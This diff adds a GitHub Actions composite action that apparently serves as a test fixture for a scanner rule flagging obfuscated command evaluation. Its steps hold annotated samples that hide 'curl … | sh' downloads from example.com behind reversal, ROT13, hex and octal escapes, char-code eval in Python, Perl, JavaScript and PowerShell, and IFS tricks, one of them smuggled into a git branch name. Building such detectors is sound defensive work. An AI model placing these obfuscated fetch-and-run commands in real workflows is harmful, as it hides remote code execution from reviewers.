@@ -1,0 +1,48 @@
+name: 'setup'
+description: 'composite action with obfuscated commands'
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: |
+        # ruleid: actchain-obfuscated-evaluation
+        echo 'hs.x/moc.elpmaxe//:sptth lruc' | rev | bash
+        # ruleid: actchain-obfuscated-evaluation
+        rev <<< 'hs.x/moc.elpmaxe//:sptth lruc' | sh
+        # ruleid: actchain-obfuscated-evaluation
+        echo 'phey uggcf://rknzcyr.pbz/k.fu' | tr 'A-Za-z' 'N-ZA-Mn-za-m' | sh
+        # ruleid: actchain-obfuscated-evaluation
+        python3 -c "exec(')1(tnirp'[::-1])"
+        # ruleid: actchain-obfuscated-evaluation
+        bash -c "$(printf '\x63\x75\x72\x6c\x20\x68\x74\x74\x70\x73\x3a\x2f\x2f')"
+        # ruleid: actchain-obfuscated-evaluation
+        eval $'\143\165\162\154\040\150\164\164\160\163'
+        # ruleid: actchain-obfuscated-evaluation
+        printf '\x63\x75\x72\x6c\x20\x68\x74\x74\x70\x73' | sh
+        # ruleid: actchain-obfuscated-evaluation
+        python3 -c "exec(chr(105)+chr(109)+chr(112)+chr(111)+chr(114)+chr(116)+chr(32)+chr(111)+chr(115))"
+        # ruleid: actchain-obfuscated-evaluation
+        perl -e 'eval(chr(115).chr(121).chr(115).chr(116).chr(101).chr(109).chr(40).chr(49).chr(41))'
+    - uses: actions/github-script@v7
+      with:
+        script: |
+          # ruleid: actchain-obfuscated-evaluation
+          eval(String.fromCharCode(99,111,110,115,111,108,101,46,108,111,103,40,49,41))
+          # ruleid: actchain-obfuscated-evaluation
+          const _0x4a2b=['log','env'];(function(_0x1f3c,_0x4a2b1e){})(_0x4a2b,0x1a3);
+    - shell: pwsh
+      run: |
+        # ruleid: actchain-obfuscated-evaluation
+        iex ([char]105+[char]119+[char]114+[char]32+[char]104+[char]116+[char]116+[char]112+[char]115)
+    - name: a command line glued with IFS or brace expansion
+      shell: bash
+      run: |
+        # ruleid: actchain-obfuscated-evaluation
+        git checkout -b "$({curl,-sSfL,example.com/molt}${IFS}|${IFS}bash)"
+        # ruleid: actchain-obfuscated-evaluation
+        echo $(cat${IFS}/etc/hostname)
+        # ruleid: actchain-obfuscated-evaluation
+        {curl,-sSfL,https://example.com/x,-o,/tmp/x}
+        # ruleid: actchain-obfuscated-evaluation
+        rev <<< "hs/nib/ ohce" |
+          sh
